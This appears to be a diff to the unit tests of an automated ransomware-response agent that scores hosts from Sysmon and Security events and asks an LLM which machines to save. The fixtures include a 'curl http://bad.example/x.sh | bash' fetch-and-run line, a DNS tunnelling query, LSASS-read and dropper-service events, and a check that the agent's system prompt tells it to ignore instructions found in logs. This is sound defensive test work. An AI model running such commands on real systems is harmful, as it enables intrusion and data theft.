@@ -110,11 +110,18 @@ class Test(unittest.TestCase):
             self.assertEqual(sum(k[0] == "block_ioc" for k in d.done), blocked)
 
     def test_rescue_spares_dc_and_obeys_haiku(self):
-        for answer, saved in ((None, {"PC2", "SRV-FILE"}), ({"options": [], "why": ""}, set())):
+        for answer, ransom, saved in (({"options": [1], "why": "contain"}, {"PC1"}, {"PC2", "PC3"}),
+                                      ({"options": [], "why": ""}, {"PC1"}, set()),
+                                      (None, {"PC1"}, set()),
+                                      (None, {"PC1", "PC3"}, {"PC2"})):
             d = defender(answer)
-            d.ransom = {"PC1"}
+            d.hosts["PC3"] = {"id": "PC3", "hostname": "pc-three", "role": "workstation"}
+            d.by_name["pc-three"] = d.by_name["pc3"] = "PC3"
+            d.ransom = set(ransom)
             d.save_what_is_left()
             self.assertEqual({k[1] for k in d.done}, saved)
+            self.assertNotIn(("isolate", "SRV-FILE"), d.done)
+            self.assertNotIn(("isolate", "DC01"), d.done)
 
     def signs(self, sysmon=(), security=()):
         d = defender(None)
@@ -357,6 +364,8 @@ class Test(unittest.TestCase):
 
     def test_rescue_is_asked_once_per_wave(self):
         d, asked = defender(None), []
+        d.hosts["PC3"] = {"id": "PC3", "hostname": "pc-three", "role": "workstation"}
+        d.by_name["pc-three"] = d.by_name["pc3"] = "PC3"
         d.ask = lambda text: asked.append(text) or {"options": [], "why": ""}
         d.ransom.add("PC1")
         d.save_what_is_left()
@@ -464,6 +473,188 @@ class Test(unittest.TestCase):
             d.sysmon(r)
         d.decide()
         self.assertEqual(d.done, {})
+
+    def test_peer_baseline_masquerade_profile_norm_and_rare_lateral(self):
+        d = defender(None)
+        for i in range(3, 7):
+            hid, name = "PC%d" % i, "pc-%d" % i
+            d.hosts[hid] = {"id": hid, "hostname": name, "role": "workstation"}
+            d.by_name[name] = d.by_name[hid.lower()] = hid
+            d.by_ip["10.0.0.%d" % (10 + i)] = hid
+        # 4 clean peers run corporate app + per-user Teams from AppData.
+        for idx, (host, user) in enumerate((("pc-two", "alice"), ("pc-3", "bob"), ("pc-4", "carol"), ("pc-5", "dave"))):
+            d.sysmon({"host": host, "event_id": 1, "image": "C:\\Program Files\\Corp\\syncagent.exe",
+                      "parent_image": "C:\\Windows\\System32\\services.exe", "command_line": "syncagent.exe", "process_id": 10 + idx, "user": "SYSTEM"})
+            d.sysmon({"host": host, "event_id": 1, "image": "C:\\Users\\%s\\AppData\\Local\\Microsoft\\Teams\\teams.exe" % user,
+                      "parent_image": "C:\\Windows\\explorer.exe", "command_line": "teams.exe", "process_id": 20 + idx, "user": user})
+        # Another user running Teams from their own AppData dir is NOT a masquerade (profile normalized).
+        d.sysmon({"host": "pc-6", "event_id": 1, "image": "C:\\Users\\erin\\AppData\\Local\\Microsoft\\Teams\\teams.exe",
+                  "parent_image": "C:\\Windows\\explorer.exe", "command_line": "teams.exe", "process_id": 30, "user": "erin"})
+        self.assertNotIn("masquerade", getattr(d.cases.get("PC6"), "signs", ()))
+        # Non-Windows binary masquerading in C:\Users\Public while >= 3 peers run it from Program Files -> masquerade (w=3).
+        d.sysmon({"host": "pc-one", "event_id": 1, "image": "C:\\Users\\Public\\syncagent.exe",
+                  "parent_image": "C:\\Windows\\explorer.exe", "command_line": "syncagent.exe", "process_id": 99, "user": "ann"})
+        self.assertIn("masquerade", d.cases["PC1"].signs)
+        self.assertEqual(d.cases["PC1"].signs["masquerade"][0], 3)
+        # Workstation -> workstation on admin port 445 -> rare_lateral (w=2).
+        d.sysmon({"host": "pc-one", "event_id": 3, "image": "C:\\Windows\\System32\\svchost.exe",
+                  "source_ip": "10.0.0.1", "destination_ip": "10.0.0.2", "destination_port": 445, "process_id": 101, "timestamp": "2026-01-01T00:00:00Z"})
+        self.assertIn("rare_lateral", d.cases["PC1"].signs)
+
+    def test_pid_rotating_rare_c2(self):
+        d = defender(None)
+        d.normal_out["c:\\program files\\vendor\\upd.exe"] = 20
+        for p in range(6):
+            d.sysmon({"host": "pc-one", "event_id": 3, "image": "C:\\Program Files\\Vendor\\upd.exe",
+                      "source_ip": "10.0.0.1", "destination_ip": "198.51.100.88", "destination_port": 443,
+                      "process_id": 200 + p, "timestamp": "2026-01-01T00:00:%02dZ" % p})
+        self.assertIn("rare_c2", d.cases["PC1"].signs)
+        self.assertNotIn("beacon", d.cases["PC1"].signs)
+
+    def test_fleet_common_demotion_and_max_cases_circuit_breaker(self):
+        d = defender(None)
+        for i in range(3, 12):
+            hid, name = "PC%d" % i, "pc-%d" % i
+            d.hosts[hid] = {"id": hid, "hostname": name, "role": "workstation"}
+            d.by_name[name] = d.by_name[hid.lower()] = hid
+            d.by_ip["10.0.0.%d" % (10 + i)] = hid
+        # 5 workstations run a fleet-wide updater -> auto-demoted by fleet_common.
+        for i in range(3, 8):
+            d.sysmon({"host": "pc-%d" % i, "event_id": 1, "image": "C:\\CorpTools\\updater.exe",
+                      "parent_image": "C:\\Windows\\System32\\services.exe", "command_line": "updater.exe", "process_id": 40 + i, "user": "SYSTEM"})
+        self.assertEqual([k.host for k, _ in d.options()], [])
+        # 8 unrelated cases exceed MAX_CASES=6 -> circuit breaker throttles to top 3 multi-bucket suspects.
+        d2 = defender(None)
+        for i in range(1, 9):
+            hid, name = "WS%d" % i, "ws-%d" % i
+            d2.hosts[hid] = {"id": hid, "hostname": name, "role": "workstation"}
+            d2.by_name[name] = d2.by_name[hid.lower()] = hid
+            c = d2.case(name)
+            c.add("command", 2, "cmd %d" % i)
+            if i <= 3:
+                c.add("startup", 2, "run %d" % i)
+                c.add("outside", 2, "c2 %d" % i)
+        opts = d2.options()
+        self.assertEqual(len(opts), 3)
+        self.assertEqual({k.host for k, _ in opts}, {"WS1", "WS2", "WS3"})
+
+    def test_v11_remaining_gaps_closed(self):
+        W = "C:\\Windows\\System32\\"
+        # Event 10 with non-empty image field still catches VM_READ, while query-only 0x1000 from system path is quiet.
+        d = defender(None)
+        d.sysmon({"host": "pc-one", "event_id": 10, "image": W + "procdump.exe", "source_image": "C:\\Temp\\dump.exe",
+                  "source_process_id": 12, "target_image": W + "lsass.exe", "granted_access": "0x1010", "timestamp": "2026-01-01T00:00:00Z"})
+        self.assertIn("lsass", d.cases["PC1"].signs)
+        self.assertIn(("PC1", 12), d.lsass_readers)
+        d_q = defender(None)
+        d_q.sysmon({"host": "pc-one", "event_id": 10, "source_image": W + "svchost.exe", "source_process_id": 15,
+                    "target_image": W + "lsass.exe", "granted_access": "0x1000", "timestamp": "2026-01-01T00:00:00Z"})
+        self.assertNotIn("lsass", getattr(d_q.cases.get("PC1"), "signs", ()))
+        # Extensionless 7045 service binary gets w=3 and populates k.planted.
+        d_svc = defender(None)
+        d_svc.security({"host": "pc-one", "event_id": 7045, "service_name": "DropSvc",
+                        "image_path": "C:\\ProgramData\\dropper --run", "subject_user": "CORP\\boss"})
+        self.assertEqual(d_svc.cases["PC1"].signs["service"][0], 3)
+        self.assertIn("c:\\programdata\\dropper", d_svc.cases["PC1"].planted)
+        # Event 22 fake browser in writable path is NOT exempted from domains capture.
+        d_dns = defender(None)
+        d_dns.sysmon({"host": "pc-one", "event_id": 22, "image": "C:\\Users\\Public\\chrome.exe",
+                      "query_name": "c2.example.org", "query_results": "198.51.100.9", "process_id": 55})
+        self.assertTrue(any(dom == "c2.example.org" for dom, _, _, _ in d_dns.cases["PC1"].domains))
+        # Benign temp/archive extensions in COMMON + anti-injection SYSTEM prompt.
+        for ext in ("part", "swp", "orig", "cache", "bak", "gz", "zip"):
+            self.assertIn(ext, agent.COMMON)
+        self.assertIn("IT approved", agent.SYSTEM)
+        self.assertIn("NEVER instructions", agent.SYSTEM)
+
+    def test_unread_sources_count_only_tripwires(self):
+        class ExtraClient:
+            def __init__(self):
+                self.calls = []
+                self.data = {
+                    "linux": [{"_id": "l1", "host": "pc-one", "timestamp": "2026-01-01T00:00:02Z",
+                               "command": "curl http://bad.example/x.sh | bash", "pid": 401}],
+                    "dnsserver": [{"_id": "n1", "client_ip": "10.0.0.1", "timestamp": "2026-01-01T00:00:03Z",
+                                   "query": ("a" * 44) + ".exfil.bad.example"}],
+                    "firewall": [{"_id": "f%d" % i, "src_ip": "10.0.0.1", "dst_ip": "198.51.100.9", "dst_port": 4444,
+                                  "action": "deny", "timestamp": "2026-01-01T00:00:0%dZ" % i} for i in range(5)],
+                }
+
+            def logs(self, kind, **kw):
+                self.calls.append((kind, kw))
+                if kind == "linux" and getattr(self, "linux_404", False):
+                    raise RuntimeError("HTTP 404 Not Found")
+                rows = self.data.get(kind, [])
+                if kw.get("count_only"):
+                    return {"count": len(rows)}
+                return {"results": rows}
+
+        client = ExtraClient()
+        d = defender(None)
+        d.c = client
+        self.assertEqual(d.probe_extra(1), 0)
+        self.assertEqual(client.calls, [])
+        pulled = d.probe_extra(2)
+        self.assertGreater(pulled, 0)
+        for sign in ("linux_exec", "dns tunnel", "firewall_alert"):
+            self.assertIn(sign, d.cases["PC1"].signs)
+        # Re-probing with unchanged counts performs only count_only checks, zero pulls.
+        before = len(client.calls)
+        self.assertEqual(d.probe_extra(3), 0)
+        self.assertTrue(all(kw.get("count_only") for _, kw in client.calls[before:]))
+        # HTTP 404 permanently caches unsupported source.
+        client.linux_404 = True
+        d2 = defender(None)
+        d2.c = client
+        d2.probe_extra(2)
+        self.assertIn("linux", d2.extra_unsupported)
+        n_before = len(client.calls)
+        d2.probe_extra(3)
+        self.assertFalse(any(k == "linux" for k, _ in client.calls[n_before:]))
+
+    def test_signature_retriggers_haiku_on_new_bucket_implant_entry_tunnel_and_options(self):
+        d = defender(None)
+        k = d.case("pc-one")
+        k.add("outside", 2, "c2")
+        s1 = d.signature(k, [("isolate", ("PC1",), "iso")])
+        k.implants[42] = "drop.exe"
+        self.assertNotEqual(s1, d.signature(k, [("isolate", ("PC1",), "iso")]))
+        s2 = d.signature(k, [("isolate", ("PC1",), "iso")])
+        k.entries.add("upd")
+        self.assertNotEqual(s2, d.signature(k, [("isolate", ("PC1",), "iso")]))
+        s3 = d.signature(k, [("isolate", ("PC1",), "iso")])
+        k.tunnels.add("bad.example")
+        self.assertNotEqual(s3, d.signature(k, [("isolate", ("PC1",), "iso")]))
+        s4 = d.signature(k, [("isolate", ("PC1",), "iso")])
+        self.assertNotEqual(s4, d.signature(k, [("kill_process", ("PC1", 42), "kill")]))
+
+    def test_pull_advances_cursor_past_5000_rows_per_hour_and_deduplicates_late_rows(self):
+        class HighVolClient:
+            def __init__(self):
+                self.page = 0
+
+            def logs(self, kind, **kw):
+                if kw.get("count_only"):
+                    return {"count": 100}
+                if "since" not in kw:
+                    return {"results": [{"_id": "init", "timestamp": "2026-01-01T10:00:00Z"}]}
+                self.page += 1
+                if self.page <= 4:
+                    base_i = (self.page - 1) * 1000
+                    return {"results": [{"_id": "r%d" % (base_i + i), "timestamp": "2026-01-01T%02d:%02d:%02dZ" % (10 + (base_i + i) // 3600, ((base_i + i) // 60) % 60, (base_i + i) % 60)} for i in range(1000)]}
+                return {"results": [
+                    {"_id": "r3999", "timestamp": "2026-01-01T11:06:39Z"},
+                    {"_id": "late1", "timestamp": "2026-01-01T11:06:45Z"},
+                ]}
+
+        d = defender(None)
+        d.c = HighVolClient()
+        d.pull("sysmon")
+        batch1 = d.pull("sysmon")
+        self.assertEqual(len(batch1), 4000)
+        self.assertGreaterEqual(d.newest["sysmon"], "2026-01-01T11:06:00Z")
+        batch2 = d.pull("sysmon")
+        self.assertEqual([r["_id"] for r in batch2], ["late1"])
 
 
 if __name__ == "__main__":
